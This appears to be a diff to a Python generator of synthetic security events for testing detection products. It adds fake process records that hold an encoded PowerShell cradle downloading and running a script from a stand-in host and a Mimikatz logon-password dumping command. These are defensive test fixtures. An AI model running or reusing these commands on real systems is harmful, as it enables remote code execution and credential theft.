@@ -1,7 +1,8 @@
-"""Mode 1 activity: a synthetic network event used when no scenario drives the profile."""
+"""Mode 1 activity: a synthetic event used when no scenario drives the profile."""
 
 from __future__ import annotations
 
+import base64
 import random
 from typing import Any
 
@@ -22,6 +23,37 @@ _USER_AGENTS = (
     "Mozilla/5.0 (X11; Linux x86_64; rv:109.0) Gecko/20100101 Firefox/118.0",
 )
 _DST_PORTS = (80, 443, 22, 3389)
+
+
+_POWERSHELL = r"C:\Windows\System32\WindowsPowerShell\v1.0\powershell.exe"
+_STAGER = "IEX (New-Object Net.WebClient).DownloadString('http://update-cdn.example/stage2.ps1')"
+
+
+def process_activity(rng: random.Random, user: dict[str, Any]) -> dict[str, Any]:
+    """A `host.process` activity for detection products: one of two suspicious launches.
+
+    `detect` names the detection model it would trigger (the `model` of a Vision One alert).
+    `rng` should be the caller's own, so the run's main random stream is untouched.
+    """
+    sha1 = f"{rng.getrandbits(160):040X}"
+    if rng.random() < 0.5:
+        encoded = base64.b64encode(_STAGER.encode("utf-16-le")).decode("ascii")
+        word = r"C:\Program Files\Microsoft Office\root\Office16\WINWORD.EXE"
+        doc = rf"C:\Users\{user['account']}\Downloads\Invoice_Nov2026.docm"
+        return {
+            "detect": "Suspicious Encoded PowerShell Spawned by Office Application",
+            "image": _POWERSHELL,
+            "command_line": f"powershell.exe -NoP -W Hidden -Enc {encoded}",
+            "parent.command_line": f'"{word}" /n "{doc}"',
+            "sha1": sha1,
+        }
+    return {
+        "detect": "Credential Dumping via Mimikatz",
+        "image": r"C:\Windows\Temp\mimikatz.exe",
+        "command_line": 'mimikatz.exe "privilege::debug" "sekurlsa::logonpasswords" exit',
+        "parent.command_line": r"C:\Windows\system32\cmd.exe",
+        "sha1": sha1,
+    }
 
 
 def synthetic_activity(rng: random.Random) -> dict[str, Any]:
